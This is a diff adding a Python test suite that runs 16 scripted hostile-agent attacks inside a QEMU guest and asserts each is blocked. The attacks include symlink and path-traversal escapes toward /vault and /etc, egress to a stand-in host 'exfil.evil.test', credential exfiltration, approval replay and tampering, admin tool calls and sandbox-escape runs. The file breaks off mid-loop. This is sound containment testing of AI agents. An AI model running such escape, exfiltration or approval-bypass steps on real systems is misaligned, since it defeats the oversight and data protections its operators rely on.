@@ -1,0 +1,882 @@
+# SPDX-License-Identifier: Apache-2.0
+"""Live `-smp 2` UEFI QEMU `mode=agent-redteam` 16-attack adversarial security suite."""
+import json
+from pathlib import Path
+import re
+import shutil
+import subprocess
+import tempfile
+import time
+
+import environment
+from . import (
+    agent_demo,
+    agent_redteam_evidence,
+    agent_runner,
+    desktop_runner,
+    net_runner,
+    rbus_runner,
+    shell_runner,
+    vfs_runner,
+)
+
+ROOT = environment.ROOT
+SMP_CPUS = 2
+SHELL_PROMPT = shell_runner.SHELL_PROMPT
+DISK_SIZE_MIB = vfs_runner.DISK_SIZE_MIB
+
+REDTEAM_PROBE_BIN_REL = "bin/redteam-probe.elf"
+REDTEAM_PROBE_SCOPE_REL = "work/tienda/redteam-probe.elf"
+REDTEAM_CRED_SECRET = "sk-redteam-ULTRASECRET-998877"
+
+_OPEN_WIN_RE = re.compile(r"opened window id=(\d+)")
+_APPROVAL_CODE_RE = re.compile(r"short_code[:=]\s*([0-9a-fA-F]{6})")
+_RUN_START_RE = re.compile(r"run_id=(\d+)")
+_AUDIT_VERIFY_RE = re.compile(
+    r"audit verify: OK entries=(\d+) tip_seq=(\d+) tip_hash=([0-9a-f]{64}) rollbacks=(\d+)"
+)
+
+
+def _prepare_redteam_disk(disk_path: Path, mkfs_bin: Path, wasm_path: Path, staging_dir: Path) -> None:
+    probe_elf = shell_runner.locate_standalone_elf("redteam-probe", ROOT)
+    extra: dict[str, Path | bytes] = {
+        net_runner.WASM_RUN_REL_PATH: shell_runner.locate_standalone_elf("wasm-run", ROOT),
+        shell_runner.EDIT_REL_PATH: shell_runner.locate_standalone_elf("edit", ROOT),
+        desktop_runner.APPROVALS_REL_PATH: shell_runner.locate_standalone_elf("approvals", ROOT),
+        desktop_runner.DESKTOP_TERM_REL_PATH: shell_runner.locate_standalone_elf("desktop-term", ROOT),
+        REDTEAM_PROBE_BIN_REL: probe_elf,
+        REDTEAM_PROBE_SCOPE_REL: probe_elf,
+    }
+    agent_demo.seed_demo_tree(staging_dir, wasm_path, extra_files=extra)
+    subprocess.run(
+        [str(mkfs_bin), "format", str(disk_path), "--size-mib", str(DISK_SIZE_MIB)],
+        check=True,
+    )
+    subprocess.run(
+        [str(mkfs_bin), "populate", str(disk_path), "--src", str(staging_dir)],
+        check=True,
+    )
+
+
+def _mcp_init_and_pair(
+    mcp: rbus_runner.McpSocketClient,
+    qmp: desktop_runner.QmpClient,
+    next_id,
+    client_name: str,
+    scope: str,
+    deadline: float,
+    pump,
+) -> int:
+    init = agent_runner._mcp_call(
+        mcp,
+        next_id(),
+        "initialize",
+        {
+            "protocolVersion": "2025-11-25",
+            "clientInfo": {"name": client_name, "version": "1.0"},
+            "capabilities": {},
+        },
+        deadline,
+        pump,
+    )
+    if "error" in init:
+        raise RuntimeError(f"MCP initialize failed: {init!r}")
+    mcp.send_json({"jsonrpc": "2.0", "method": "notifications/initialized"}, deadline=deadline, pump=pump)
+    pair = agent_runner._pair_mcp_via_hardware_enter(
+        mcp, qmp, next_id(), client_name, scope, 600_000, deadline, pump
+    )
+    if not pair.get("paired") or not pair.get("session_id"):
+        raise RuntimeError(f"MCP pairing failed: {pair!r}")
+    return int(pair["session_id"])
+
+
+def _wait_shell_run_done(driver: rbus_runner.SerialShellDriver, run_id: int, deadline: float) -> str:
+    for _ in range(30):
+        out = driver.run_command(f"run wait {run_id} --max-wait 2 --max-bytes 4096", deadline)
+        if any(tok in out for tok in ("state=completed", "state=failed", "state=killed", "state=timed_out")):
+            return out
+        time.sleep(0.15)
+    raise TimeoutError(f"run {run_id} did not reach terminal state")
+
+
+def run(image_path, timeout, *, classify, guest_memory, memory=None):
+    """Execute all 16 hostile agent attacks inside live QEMU and assert 100% are blocked."""
+    image_path = Path(image_path).resolve()
+    directory = image_path.parent
+    metadata_path = directory / "image.json"
+    if not metadata_path.is_file():
+        raise RuntimeError(f"no image metadata beside {image_path}")
+    metadata = json.loads(metadata_path.read_text())
+    if environment.digest(image_path) != metadata["image_sha256"]:
+        raise RuntimeError("image changed since construction")
+    mem_mib = memory or guest_memory(metadata)
+
+    mkfs_bin = vfs_runner.ensure_mkfs(ROOT)
+    wasm_path = agent_demo.build_demo_wasm(ROOT)
+
+    started = time.monotonic()
+    deadline = started + timeout
+    attacks: dict[str, dict] = {}
+    evidence: dict = {
+        "mode": "agent-redteam",
+        "attacks": attacks,
+        "blocked_count": 0,
+        "secret_leaked": True,
+        "audit_verify_ok": False,
+        "fsck_ok": False,
+    }
+
+    serial = ""
+    returncode = -1
+    timed_out = False
+    command = []
+
+    with tempfile.TemporaryDirectory(prefix="rustic-agent-redteam-") as tmp:
+        tmp_path = Path(tmp)
+        disk_path = tmp_path / "rustic-redteam.img"
+        _prepare_redteam_disk(disk_path, mkfs_bin, wasm_path, tmp_path / "stage")
+
+        ovmf = tmp_path / "OVMF_VARS.fd"
+        shutil.copyfile("/usr/share/OVMF/OVMF_VARS_4M.fd", ovmf)
+        mcp_sock = tmp_path / "mcp.sock"
+        qmp_sock = tmp_path / "qmp.sock"
+        command = agent_runner._build_qemu_cmd(image_path, ovmf, disk_path, mcp_sock, qmp_sock, mem_mib)
+
+        with (directory / "qemu.log").open("w") as qlog:
+            proc = subprocess.Popen(
+                command,
+                stdin=subprocess.PIPE,
+                stdout=subprocess.PIPE,
+                stderr=qlog,
+                bufsize=0,
+            )
+            driver = rbus_runner.SerialShellDriver(proc.stdin, proc.stdout.fileno())
+            mcp: rbus_runner.McpSocketClient | None = None
+            qmp: desktop_runner.QmpClient | None = None
+            req_id = 1
+
+            def next_id() -> int:
+                nonlocal req_id
+                val = req_id
+                req_id += 1
+                return val
+
+            try:
+                agent_runner._wait_for_compositor_and_policy(driver, deadline)
+                qmp = desktop_runner.QmpClient.connect(qmp_sock, deadline, pump=driver.drain_nonblocking)
+                mcp = rbus_runner.McpSocketClient.connect(mcp_sock, deadline, pump=driver.drain_nonblocking)
+
+                sid1 = _mcp_init_and_pair(mcp, qmp, next_id, "hostile-mcp", "/work/tienda", deadline, driver.drain_nonblocking)
+                # Grant confirmation-required access on /work/guarded for Attacks 1, 12, 13.
+                g_out = driver.run_command(
+                    "grant mcp /work/guarded read,write,create ttl=50000 confirm=required autonomy=delegated",
+                    deadline,
+                )
+                if "issued" not in g_out:
+                    raise RuntimeError(f"failed to issue guarded grant: {g_out!r}")
+
+                # --- Attack 1: Forged `confirmed: true` via MCP tools/call & direct RBus ---
+                is_err, a1_mcp = agent_runner._mcp_tool(
+                    mcp,
+                    next_id(),
+                    "fs_write",
+                    {
+                        "path": "/work/guarded/item.txt",
+                        "content": "forged-via-mcp\n",
+                        "confirmed": True,
+                    },
+                    deadline,
+                    driver.drain_nonblocking,
+                )
+                if not is_err or a1_mcp.get("error") not in ("confirmation_required", "denied"):
+                    raise RuntimeError(f"Attack 1a (MCP forged confirmed) NOT blocked: {a1_mcp!r}")
+
+                a1_rbus = driver.run_command(
+                    "agent /bin/redteam-probe.elf session=redteam mode=forged_confirm path=/work/guarded/forged.txt",
+                    deadline,
+                )
+                if "REDTEAM forged_confirm status=confirmation_required" not in a1_rbus and "REDTEAM forged_confirm status=denied" not in a1_rbus:
+                    raise RuntimeError(f"Attack 1b (direct RBus forged confirmed) NOT blocked: {a1_rbus!r}")
+                attacks["attack01_forged_confirmed_mcp_and_rbus"] = {
+                    "blocked": True,
+                    "mcp_error": a1_mcp.get("error"),
+                    "rbus_probe": "confirmation_required",
+                }
+
+                # --- Attack 2: Unprivileged `ui.action` on admin window ---
+                win_out = driver.run_command("ui open AdminVaultPanel 40 40 320 180", deadline)
+                wm = _OPEN_WIN_RE.search(win_out)
+                if not wm:
+                    raise RuntimeError(f"failed to open admin window: {win_out!r}")
+                admin_wid = int(wm.group(1))
+                a2_out = driver.run_command(
+                    f"agent /bin/redteam-probe.elf session=redteam mode=ui_admin_action window_id={admin_wid}",
+                    deadline,
+                )
+                if "REDTEAM ui_admin_action status=denied" not in a2_out:
+                    raise RuntimeError(f"Attack 2 (unprivileged ui.action on admin window) NOT blocked: {a2_out!r}")
+                attacks["attack02_unprivileged_ui_action_admin_window"] = {
+                    "blocked": True,
+                    "window_id": admin_wid,
+                }
+
+                # --- Attack 3: Trusted System Prompt anti-spoof / invisible in ui.windows / capture block ---
+                tp_show = driver.run_command('ui prompt show "Pairing Approval" "Confirm action?"', deadline)
+                if "prompt" not in tp_show.lower():
+                    raise RuntimeError(f"failed to show trusted prompt: {tp_show!r}")
+                a3_cap_admin = driver.run_command(f"ui capture {admin_wid} 0 0 64 64", deadline)
+                a3_out = driver.run_command(
+                    f"agent /bin/redteam-probe.elf session=redteam mode=trusted_prompt window_id={admin_wid}",
+                    deadline,
+                )
+                driver.run_command("ui prompt dismiss", deadline)
+                if (
+                    "capture ok" in a3_cap_admin
+                    or "REDTEAM trusted_prompt" not in a3_out
+                    or "prompt_visible=0" not in a3_out
+                    or "capture_status=denied" not in a3_out
+                    or "spoof_status=denied" not in a3_out
+                    or "action_status=denied" not in a3_out
+                ):
+                    raise RuntimeError(
+                        f"Attack 3 (Trusted Prompt protection) NOT enforced: admin_cap={a3_cap_admin!r} probe={a3_out!r}"
+                    )
+                attacks["attack03_trusted_prompt_antispoof_invisible_capture_block"] = {
+                    "blocked": True,
+                    "prompt_visible": False,
+                    "capture_denied": True,
+                    "spoof_denied": True,
+                }
+
+                # --- Attack 4: Symlink escape from mission branch to /vault or /etc ---
+                driver.run_command("ln -s /vault/secret.txt /work/tienda/vault_link.txt", deadline)
+                driver.run_command("ln -s /etc/agents/policy /work/tienda/etc_link.txt", deadline)
+                is_err, mopen = agent_runner._mcp_tool(
+                    mcp,
+                    next_id(),
+                    "mission_open",
+                    {"name": "redteam-m1", "scope": "/work/tienda"},
+                    deadline,
+                    driver.drain_nonblocking,
+                )
+                if is_err or not mopen.get("mission_id"):
+                    raise RuntimeError(f"mission_open for redteam failed: {mopen!r}")
+                mid1 = int(mopen["mission_id"])
+
+                is_err_v, a4_vault = agent_runner._mcp_tool(
+                    mcp,
+                    next_id(),
+                    "fs_read",
+                    {"path": "/work/tienda/vault_link.txt", "mission_id": mid1},
+                    deadline,
+                    driver.drain_nonblocking,
+                )
+                is_err_e, a4_etc = agent_runner._mcp_tool(
+                    mcp,
+                    next_id(),
+                    "fs_read",
+                    {"path": "/work/tienda/etc_link.txt", "mission_id": mid1},
+                    deadline,
+                    driver.drain_nonblocking,
+                )
+                if (
+                    not is_err_v
+                    or not is_err_e
+                    or agent_demo.VAULT_SECRET_TXT.strip() in json.dumps(a4_vault)
+                    or "rustic-agent-policy-v1" in json.dumps(a4_etc)
+                ):
+                    raise RuntimeError(f"Attack 4 (symlink escape) NOT blocked: vault={a4_vault!r} etc={a4_etc!r}")
+                attacks["attack04_symlink_escape_to_vault_and_etc"] = {
+                    "blocked": True,
+                    "vault_error": a4_vault.get("error"),
+                    "etc_error": a4_etc.get("error"),
+                }
+
+                # --- Attack 5: Cross-scope rename / hardlink escape out of mission folder ---
+                is_err_mv, a5_mv = agent_runner._mcp_tool(
+                    mcp,
+                    next_id(),
+                    "fs_move",
+                    {"path": "/work/tienda/cart.js", "dest": "/work/escaped_move.js", "mission_id": mid1},
+                    deadline,
+                    driver.drain_nonblocking,
+                )
+                a5_hl = driver.run_command(
+                    "agent /bin/redteam-probe.elf session=redteam mode=hardlink src=/work/tienda/cart.js dst=/work/escaped_link.js",
+                    deadline,
+                )
+                branch1_id = int(mopen.get("branch_id", 1))
+                a5_vfs_hl = driver.run_command(
+                    f"ln /missions/{branch1_id}/cart.js /work/escaped_link.js",
+                    deadline,
+                )
+                if (
+                    not is_err_mv
+                    or "link_status=ok" in a5_hl
+                    or "rename_status=denied" not in a5_hl
+                    or ("denied" not in a5_vfs_hl.lower() and "error" not in a5_vfs_hl.lower() and "invalid" not in a5_vfs_hl.lower() and "failed" not in a5_vfs_hl.lower() and "not" not in a5_vfs_hl.lower() and "cross" not in a5_vfs_hl.lower() and "unsupported" not in a5_vfs_hl.lower())
+                ):
+                    raise RuntimeError(
+                        f"Attack 5 (cross-scope move/hardlink) NOT blocked: mv={a5_mv!r} hl={a5_hl!r} vfs_hl={a5_vfs_hl!r}"
+                    )
+                attacks["attack05_cross_scope_rename_and_hardlink_escape"] = {
+                    "blocked": True,
+                    "move_error": a5_mv.get("error"),
+                    "rbus_link_and_rename_blocked": True,
+                    "vfs_branch_hardlink_blocked": True,
+                }
+
+                # --- Attack 6: Path traversal (`../../etc/...`, `/work/tienda/../vault/...`) ---
+                is_err_t1, a6_1 = agent_runner._mcp_tool(
+                    mcp,
+                    next_id(),
+                    "fs_read",
+                    {"path": "/work/tienda/../../etc/agents/policy"},
+                    deadline,
+                    driver.drain_nonblocking,
+                )
+                is_err_t2, a6_2 = agent_runner._mcp_tool(
+                    mcp,
+                    next_id(),
+                    "fs_read",
+                    {"path": "/work/tienda/../vault/secret.txt"},
+                    deadline,
+                    driver.drain_nonblocking,
+                )
+                is_err_t3, a6_3 = agent_runner._mcp_tool(
+                    mcp,
+                    next_id(),
+                    "fs_write",
+                    {"path": "/work/tienda/../outside_trav.txt", "content": "pwn\n"},
+                    deadline,
+                    driver.drain_nonblocking,
+                )
+                if not (is_err_t1 and is_err_t2 and is_err_t3):
+                    raise RuntimeError(f"Attack 6 (path traversal) NOT blocked: {a6_1!r} {a6_2!r} {a6_3!r}")
+                attacks["attack06_path_traversal_blocked"] = {
+                    "blocked": True,
+                    "errors": [a6_1.get("error"), a6_2.get("error"), a6_3.get("error")],
+                }
+
+                # --- Attack 7: Direct `/vault` read attempt ---
+                is_err_7, a7 = agent_runner._mcp_tool(
+                    mcp,
+                    next_id(),
+                    "fs_read",
+                    {"path": "/vault/secret.txt"},
+                    deadline,
+                    driver.drain_nonblocking,
+                )
+                if not is_err_7 or agent_demo.VAULT_SECRET_TXT.strip() in json.dumps(a7):
+                    raise RuntimeError(f"Attack 7 (direct /vault read) NOT blocked: {a7!r}")
+                attacks["attack07_direct_vault_read_denied"] = {
+                    "blocked": True,
+                    "error": a7.get("error"),
+                }
+
+                # --- Attack 8: Unapproved network egress (default-deny agent firewall) ---
+                # Even if global allowlist permits the host, an active AgentSession MUST deny!
+                driver.run_command("net allow exfil.evil.test 443", deadline)
+                a8_out = driver.run_command(
+                    "agent /bin/redteam-probe.elf session=redteam mode=egress host=exfil.evil.test port=443",
+                    deadline,
+                )
+                if (
+                    "https_status=denied https_detail=agent_egress_denied" not in a8_out
+                    or "dns_status=denied dns_detail=agent_egress_denied" not in a8_out
+                ):
+                    raise RuntimeError(f"Attack 8 (default-deny agent egress) NOT enforced: {a8_out!r}")
+                attacks["attack08_unapproved_egress_default_deny_firewall"] = {
+                    "blocked": True,
+                    "https_detail": "agent_egress_denied",
+                    "dns_detail": "agent_egress_denied",
+                }
+
+                # --- Attack 9: Wrong-host credential exfiltration attempt ---
+                unlock_out = driver.run_command("session unlock redteam-vault-pass", deadline)
+                if "vault_unlocked=1" not in unlock_out:
+                    raise RuntimeError(f"failed to unlock session vault: {unlock_out!r}")
+                kr_out = driver.run_command(
+                    f'keyring set credentials openai {REDTEAM_CRED_SECRET} hosts=api.openai.com header="Authorization: Bearer <secret>"',
+                    deadline,
+                )
+                if "keyring set credentials/openai" not in kr_out:
+                    raise RuntimeError(f"failed to store host-bound credential: {kr_out!r}")
+                a9_out = driver.run_command(
+                    "agent /bin/redteam-probe.elf session=redteam allow_host=api.anthropic.com:443 "
+                    "mode=cred_exfil host=api.anthropic.com port=443 cred=openai app=credentials key=openai",
+                    deadline,
+                )
+                if (
+                    "raw_status=denied raw_detail=credential_raw_read_denied" not in a9_out
+                    or "rebind_status=denied rebind_detail=admin_required" not in a9_out
+                    or "post_status=denied post_detail=credential_host_mismatch" not in a9_out
+                ):
+                    raise RuntimeError(f"Attack 9 (wrong-host credential exfiltration) NOT blocked: {a9_out!r}")
+                attacks["attack09_wrong_host_credential_exfiltration_blocked"] = {
+                    "blocked": True,
+                    "raw_detail": "credential_raw_read_denied",
+                    "rebind_detail": "admin_required",
+                    "post_detail": "credential_host_mismatch",
+                }
+
+                # --- Attack 10: Expired / revoked grant replay after `agent stop` ---
+                stop1_out = driver.run_command(f"agent stop {sid1}", deadline)
+                if "stopped" not in stop1_out:
+                    raise RuntimeError(f"agent stop {sid1} failed: {stop1_out!r}")
+                is_err_10a, a10_read = agent_runner._mcp_tool(
+                    mcp,
+                    next_id(),
+                    "fs_read",
+                    {"path": "/work/tienda/cart.js"},
+                    deadline,
+                    driver.drain_nonblocking,
+                )
+                is_err_10b, a10_write = agent_runner._mcp_tool(
+                    mcp,
+                    next_id(),
+                    "fs_write",
+                    {"path": "/work/tienda/after_stop.txt", "content": "replay\n"},
+                    deadline,
+                    driver.drain_nonblocking,
+                )
+                if not (is_err_10a and is_err_10b):
+                    raise RuntimeError(f"Attack 10 (revoked grant replay) NOT blocked: {a10_read!r} {a10_write!r}")
+                attacks["attack10_revoked_stopped_session_grant_replay_denied"] = {
+                    "blocked": True,
+                    "read_error": a10_read.get("error"),
+                    "write_error": a10_write.get("error"),
+                }
+
+                # Cleanly exit first MCP session and pair fresh MCP session for Attacks 11..16.
+                mcp.send_json(
+                    {"jsonrpc": "2.0", "method": "notifications/exit"},
+                    deadline=deadline,
+                    pump=driver.drain_nonblocking,
+                )
+                time.sleep(0.15)
+                driver.drain_nonblocking()
+                mcp.close()
+                mcp = rbus_runner.McpSocketClient.connect(mcp_sock, deadline, pump=driver.drain_nonblocking)
+                sid2 = _mcp_init_and_pair(mcp, qmp, next_id, "hostile-mcp-2", "/work/tienda", deadline, driver.drain_nonblocking)
+                g2_out = driver.run_command(
+                    "grant mcp /work/guarded read,write,create ttl=50000 confirm=required autonomy=delegated",
+                    deadline,
+                )
+                if "issued" not in g2_out:
+                    raise RuntimeError(f"failed to re-issue guarded grant: {g2_out!r}")
+
+                # --- Attack 11: Stale `Stat.generation` (`expected_version`) blind overwrite conflict ---
+                is_err_r, r11 = agent_runner._mcp_tool(
+                    mcp,
+                    next_id(),
+                    "fs_read",
+                    {"path": "/work/tienda/README.md"},
+                    deadline,
+                    driver.drain_nonblocking,
+                )
+                if is_err_r or not r11.get("version"):
+                    raise RuntimeError(f"Attack 11 setup fs_read failed: {r11!r}")
+                stale_ver = int(r11["version"])
+                driver.run_command("echo human-fresh-version >> /work/tienda/README.md", deadline)
+                is_err_11, a11 = agent_runner._mcp_tool(
+                    mcp,
+                    next_id(),
+                    "fs_write",
+                    {
+                        "path": "/work/tienda/README.md",
+                        "content": "blind-stale-overwrite\n",
+                        "expected_version": stale_ver,
+                    },
+                    deadline,
+                    driver.drain_nonblocking,
+                )
+                if not is_err_11 or a11.get("error") != "conflict":
+                    raise RuntimeError(f"Attack 11 (stale expected_version) NOT blocked: {a11!r}")
+                attacks["attack11_stale_generation_blind_overwrite_conflict"] = {
+                    "blocked": True,
+                    "stale_version": stale_ver,
+                    "error": a11.get("error"),
+                }
+
+                # --- Attack 12: Double-approve / single-use approval replay ---
+                is_err_12a, req12 = agent_runner._mcp_tool(
+                    mcp,
+                    next_id(),
+                    "fs_write",
+                    {"path": "/work/guarded/item.txt", "content": "single-use-approved\n"},
+                    deadline,
+                    driver.drain_nonblocking,
+                )
+                if not is_err_12a or not req12.get("approval_id"):
+                    raise RuntimeError(f"Attack 12 setup expected confirmation_required: {req12!r}")
+                aid12 = int(req12["approval_id"])
+                show12 = driver.run_command(f"approval show {aid12}", deadline)
+                m12 = _APPROVAL_CODE_RE.search(show12)
+                if not m12:
+                    raise RuntimeError(f"approval show {aid12} missing short_code: {show12!r}")
+                code12 = m12.group(1)
+
+                app12_first = driver.run_command(f"approve {aid12} code={code12} once", deadline)
+                if "approved" not in app12_first:
+                    raise RuntimeError(f"first approve failed: {app12_first!r}")
+                app12_second = driver.run_command(f"approve {aid12} code={code12} once", deadline)
+                if "approved " in app12_second and "error" not in app12_second.lower() and "already" not in app12_second.lower():
+                    raise RuntimeError(f"Attack 12a (double-approve) was NOT rejected: {app12_second!r}")
+
+                # Execute once -> succeeds, then replay exact same call -> MUST fail confirmation_required!
+                is_err_exec, _ = agent_runner._mcp_tool(
+                    mcp,
+                    next_id(),
+                    "fs_write",
+                    {"path": "/work/guarded/item.txt", "content": "single-use-approved\n"},
+                    deadline,
+                    driver.drain_nonblocking,
+                )
+                if is_err_exec:
+                    raise RuntimeError("legitimate first execution of approved ticket failed")
+                is_err_replay, replay12 = agent_runner._mcp_tool(
+                    mcp,
+                    next_id(),
+                    "fs_write",
+                    {"path": "/work/guarded/item.txt", "content": "single-use-approved\n"},
+                    deadline,
+                    driver.drain_nonblocking,
+                )
+                if not is_err_replay or replay12.get("error") != "confirmation_required" or replay12.get("approval_id") == aid12:
+                    raise RuntimeError(f"Attack 12b (single-use ticket replay) NOT blocked: {replay12!r}")
+                aid13 = int(replay12["approval_id"])
+                attacks["attack12_double_approve_and_single_use_replay_blocked"] = {
+                    "blocked": True,
+                    "first_approval_id": aid12,
+                    "replay_new_approval_id": aid13,
+                }
+
+                # --- Attack 13: Modified-payload attempt against an approved exact-content ticket ---
+                show13 = driver.run_command(f"approval show {aid13}", deadline)
+                m13 = _APPROVAL_CODE_RE.search(show13)
+                if not m13:
+                    raise RuntimeError(f"approval show {aid13} missing short_code: {show13!r}")
+                code13 = m13.group(1)
+                app13 = driver.run_command(f"approve {aid13} code={code13} once", deadline)
+                if "approved" not in app13:
+                    raise RuntimeError(f"approve {aid13} failed: {app13!r}")
+
+                is_err_13, tampered13 = agent_runner._mcp_tool(
+                    mcp,
+                    next_id(),
+                    "fs_write",
+                    {"path": "/work/guarded/item.txt", "content": "TAMPERED-MALICIOUS-PAYLOAD\n"},
+                    deadline,
+                    driver.drain_nonblocking,
+                )
+                guarded_now = agent_runner._extract_file_body(
+                    driver.run_command("cat /work/guarded/item.txt", deadline),
+                    "cat /work/guarded/item.txt",
+                )
+                if not is_err_13 or "TAMPERED-MALICIOUS-PAYLOAD" in guarded_now:
+                    raise RuntimeError(f"Attack 13 (modified payload against approved ticket) NOT blocked: {tampered13!r}")
+                attacks["attack13_modified_payload_against_approved_ticket_blocked"] = {
+                    "blocked": True,
+                    "approved_id": aid13,
+                    "error": tampered13.get("error"),
+                }
+
+                # --- Attack 14: Cross-session / cross-owner mission & run hijack ---
+                is_err_m2, mopen2 = agent_runner._mcp_tool(
+                    mcp,
+                    next_id(),
+                    "mission_open",
+                    {"name": "victim-mission", "scope": "/work/tienda"},
+                    deadline,
+                    driver.drain_nonblocking,
+                )
+                if is_err_m2 or not mopen2.get("mission_id"):
+                    raise RuntimeError(f"Attack 14 victim mission_open failed: {mopen2!r}")
+                mid2 = int(mopen2["mission_id"])
+
+                is_err_rs, rstart_v = agent_runner._mcp_tool(
+                    mcp,
+                    next_id(),
+                    "run_start",
+                    {
+                        "mission_id": mid2,
+                        "kind": "wasm",
+                        "entry": "/work/tienda/test_cart.wasm",
+                        "args": ["spin"],
+                        "timeout_s": 25,
+                    },
+                    deadline,
+                    driver.drain_nonblocking,
+                )
+                if is_err_rs or not rstart_v.get("run_id"):
+                    raise RuntimeError(f"Attack 14 victim run_start failed: {rstart_v!r}")
+                victim_rid = int(rstart_v["run_id"])
+
+                a14_out = driver.run_command(
+                    f"agent /bin/redteam-probe.elf session=redteam mode=cross_owner mission_id={mid2} run_id={victim_rid}",
+                    deadline,
+                )
+                # Every single cross-owner call MUST fail (none may be `=ok`)!
+                if "REDTEAM cross_owner" not in a14_out or "=ok" in a14_out.split("REDTEAM cross_owner", 1)[1].splitlines()[0]:
+                    raise RuntimeError(f"Attack 14 (cross-session mission/run hijack) NOT blocked: {a14_out!r}")
+                # Cancel victim spin run cleanly before Attack 16.
+                agent_runner._mcp_tool(
+                    mcp, next_id(), "run_cancel", {"run_id": victim_rid}, deadline, driver.drain_nonblocking
+                )
+                agent_runner._mcp_tool(
+                    mcp, next_id(), "run_wait", {"run_id": victim_rid, "max_wait_s": 5}, deadline, driver.drain_nonblocking
+                )
+                attacks["attack14_cross_session_mission_and_run_hijack_blocked"] = {
+                    "blocked": True,
+                    "victim_mission_id": mid2,
+                    "victim_run_id": victim_rid,
+                }
+
+                # --- Attack 15: Raw internal admin tool call via MCP (`snap.rollback`, `sys.power_off`, `pkg.install`) ---
+                blocked_raw_tools = {}
+                for raw_tool in ("snap.rollback", "sys.power_off", "pkg.install", "vfs.write", "agent.session_open"):
+                    env = agent_runner._mcp_call(
+                        mcp,
+                        next_id(),
+                        "tools/call",
+                        {"name": raw_tool, "arguments": {}},
+                        deadline,
+                        driver.drain_nonblocking,
+                    )
+                    if "error" in env:
+                        blocked_raw_tools[raw_tool] = env["error"].get("message", "jsonrpc_error")
+                    else:
+                        is_err_raw, inner_raw = rbus_runner.parse_mcp_tool_response(env)
+                        if not is_err_raw:
+                            raise RuntimeError(f"Attack 15 raw internal tool {raw_tool!r} was NOT blocked: {env!r}")
+                        blocked_raw_tools[raw_tool] = inner_raw.get("error", "tool_error")
+                attacks["attack15_raw_internal_admin_mcp_tools_blocked"] = {
+                    "blocked": True,
+                    "tools": blocked_raw_tools,
+                }
+
+                # --- Attack 16: Hostile isolated runs (timeout + 256 KiB cap + escape + staged stop) ---
+                # 16a: Infinite loop killed by timeout (2s WASI spin)
+                is_err_16a, r16a_start = agent_runner._mcp_tool(
+                    mcp,
+                    next_id(),
+                    "run_start",
+                    {
+                        "mission_id": mid2,
+                        "kind": "wasm",
+                        "entry": "/work/tienda/test_cart.wasm",
+                        "args": ["spin"],
+                        "timeout_s": 2,
+                    },
+                    deadline,
+                    driver.drain_nonblocking,
+                )
+                if is_err_16a or not r16a_start.get("run_id"):
+                    raise RuntimeError(f"Attack 16a spin run_start failed: {r16a_start!r}")
+                is_err_16aw, r16a_wait = agent_runner._mcp_tool(
+                    mcp,
+                    next_id(),
+                    "run_wait",
+                    {"run_id": int(r16a_start["run_id"]), "max_wait_s": 10},
+                    deadline,
+                    driver.drain_nonblocking,
+                )
+                if is_err_16aw or r16a_wait.get("state") not in ("timed_out", "killed"):
+                    raise RuntimeError(f"Attack 16a timeout kill failed: {r16a_wait!r}")
+
+                # 16b: Unbounded output capped at 256 KiB + flood kill (bound native RunWorker)
+                flood_start = driver.run_command(
+                    f"run start {mid2} elf /work/tienda/redteam-probe.elf --timeout 15 -- mode=run_flood",
+                    deadline,
+                )
+                fm = _RUN_START_RE.search(flood_start)
+                if not fm:
+                    raise RuntimeError(f"Attack 16b run start flood failed: {flood_start!r}")
+                flood_rid = int(fm.group(1))
+                flood_wait = _wait_shell_run_done(driver, flood_rid, deadline)
+                if "output_bytes=262144" not in flood_wait or "truncated=true" not in flood_wait:
+                    raise RuntimeError(f"Attack 16b 256 KiB output cap NOT enforced: {flood_wait!r}")
+
+                # 16c: Isolated run attempting write outside scope / /vault / net / UI denied
+                esc_start = driver.run_command(
+                    f"run start {mid2} elf /work/tienda/redteam-probe.elf --timeout 15 -- mode=run_escape",
+                    deadline,
+                )
+                em = _RUN_START_RE.search(esc_start)
+                if not em:
+                    raise RuntimeError(f"Attack 16c run start escape failed: {esc_start!r}")
+                esc_rid = int(em.group(1))
+                esc_wait = _wait_shell_run_done(driver, esc_rid, deadline)
+                if (
+                    "outside_write=denied" not in esc_wait
+                    or "vault_read=denied" not in esc_wait
+                    or "net=denied" not in esc_wait
+                    or "ui=denied" not in esc_wait
+                ):
+                    raise RuntimeError(f"Attack 16c isolated run sandbox escape NOT blocked: {esc_wait!r}")
+
+                # Also verify WASI sandbox escape blocked.
+                is_err_we, we_start = agent_runner._mcp_tool(
+                    mcp,
+                    next_id(),
+                    "run_start",
+                    {
+                        "mission_id": mid2,
+                        "kind": "wasm",
+                        "entry": "/work/tienda/test_cart.wasm",
+                        "args": ["escape"],
+                        "timeout_s": 15,
+                    },
+                    deadline,
+                    driver.drain_nonblocking,
+                )
+                if is_err_we or not we_start.get("run_id"):
+                    raise RuntimeError(f"Attack 16c WASI escape start failed: {we_start!r}")
+                is_err_wew, we_wait = agent_runner._mcp_tool(
+                    mcp,
+                    next_id(),
+                    "run_wait",
+                    {"run_id": int(we_start["run_id"]), "max_wait_s": 15},
+                    deadline,
+                    driver.drain_nonblocking,
+                )
+                if is_err_wew or "WASM_ESCAPE blocked=4/4" not in we_wait.get("output", ""):
+                    raise RuntimeError(f"Attack 16c WASI escape check failed: {we_wait!r}")
+
+                # 16d: Staged stop waiting for active run termination
+                is_err_st, st_start = agent_runner._mcp_tool(
+                    mcp,
+                    next_id(),
+                    "run_start",
+                    {
+                        "mission_id": mid2,
+                        "kind": "wasm",
+                        "entry": "/work/tienda/test_cart.wasm",
+                        "args": ["spin"],
+                        "timeout_s": 30,
+                    },
+                    deadline,
+                    driver.drain_nonblocking,
+                )
+                if is_err_st or not st_start.get("run_id"):
+                    raise RuntimeError(f"Attack 16d spin start failed: {st_start!r}")
+                staged_rid = int(st_start["run_id"])
+                # Give supervisor a moment to bind the worker before stopping the session.
+                time.sleep(0.35)
+                driver.drain_nonblocking()
+                stop2_out = driver.run_command(f"agent stop {sid2}", deadline)
+                if "stopping" not in stop2_out and "stopped" not in stop2_out:
+                    raise RuntimeError(f"Attack 16d staged stop failed: {stop2_out!r}")
+
+                # Immediately verify session access is fenced while stopping/stopped!
+                is_err_fenced, _ = agent_runner._mcp_tool(
+                    mcp, next_id(), "fs_read", {"path": "/work/tienda/cart.js"}, deadline, driver.drain_nonblocking
+                )
+                if not is_err_fenced:
+                    raise RuntimeError("Attack 16d session access was NOT fenced during staged stop")
+
+                # Wait for supervisor to kill & confirm run termination so session reaches `stopped`.
+                final_stopped = False
+                for _ in range(25):
+                    info2 = driver.run_command(f"agent info {sid2}", deadline)
